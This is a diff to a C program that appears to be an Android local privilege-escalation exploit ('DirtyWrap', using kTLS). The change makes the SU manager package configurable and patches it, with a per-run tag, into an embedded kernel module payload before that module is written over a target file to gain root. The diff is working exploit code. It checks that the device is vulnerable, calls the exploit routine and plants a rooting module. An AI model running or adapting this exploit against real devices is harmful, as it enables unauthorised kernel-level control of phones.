@@ -251,6 +251,7 @@ extern uint32_t libcxx_mutex_off;
 
 static char g_run_tag[24];   /* unique per-run marker suffix, e.g. "31415" */
 static const char *g_stage = "/data/local/tmp/dwroot";  /* overridable via argv[1] */
+static char g_manager[40];   /* su manager package (argv[2] or conf) */
 
 asm(
     ".section .rodata\n"
@@ -365,8 +366,25 @@ static int patch_ko(void) {
              ko->android_release, ko->kver_major, ko->kver_minor);
 
     size_t len = (size_t)(ko->end - ko->start);
+    char *buf = malloc(len);
+    if (!buf) return -1;
+    memcpy(buf, ko->start, len);
+    /* bake the SU manager package and this run's marker id into the KO's
+     * umh command template (fixed-size placeholders in lkm/dfroot.c) */
+    for (size_t i = 0; i + 16 < len; i++) {
+        if (!memcmp(buf + i, "SUKISU_PKG", 10)) {
+            memset(buf + i, 0, 39);
+            strncpy(buf + i, g_manager, 38);
+            i += 39;
+        } else if (!memcmp(buf + i, "RUNTAG", 6)) {
+            memset(buf + i, 0, 23);
+            strncpy(buf + i, g_run_tag, 22);
+            i += 23;
+        }
+    }
     printf("patch: %s <- dfroot.ko (%zu bytes)\n", libcxx_ko_target, len);
-    int ret = patch_file_dw(libcxx_ko_target, ko->start, len, 0, 1);
+    int ret = patch_file_dw(libcxx_ko_target, buf, len, 0, 1);
+    free(buf);
     if (ret) printf("patch: %s patch failed: %d\n", libcxx_ko_target, ret);
     return ret;
 }
@@ -490,10 +508,33 @@ static int setup(void) {
         write(cfd, line, (size_t)n);
         close(cfd);
     }
+    /* su manager may come from argv[2] or the conf's su_manager line */
+    if (g_manager[0] == '\0') {
+        strcpy(g_manager, "com.sukisu.nova");
+        int fd = open(conf_path, O_RDONLY);
+        if (fd >= 0) {
+            char cbuf[1024];
+            int n = read(fd, cbuf, sizeof(cbuf) - 1);
+            close(fd);
+            if (n > 0) {
+                cbuf[n] = '\0';
+                char *m = strstr(cbuf, "su_manager=");
+                if (m) {
+                    m += strlen("su_manager=");
+                    char *e = strchr(m, '\n');
+                    if (e && (size_t)(e - m) < sizeof(g_manager)) {
+                        memcpy(g_manager, m, (size_t)(e - m));
+                        g_manager[e - m] = '\0';
+                    }
+                }
+            }
+        }
+    }
 
     printf("=== setup ===\n");
     printf("found ko_target: %s\n", ko_target);
     printf("run tag: %s\n", g_run_tag);
+    printf("su manager: %s\n", g_manager);
     if (ktls_setup() != 0) {
         printf("ERROR: kTLS unavailable - device not vulnerable to DirtyWrap\n");
         return 2;
@@ -606,6 +647,7 @@ static int sh_run(const char *cmd) {
 int main(int argc, char **argv) {
     setvbuf(stdout, NULL, _IONBF, 0);
     if (argc > 1 && argv[1][0] == '/') g_stage = argv[1];
+    if (argc > 2) snprintf(g_manager, sizeof(g_manager), "%s", argv[2]);
     int s = setup();
     if (s != 0) return s;
     int rc = exploit();
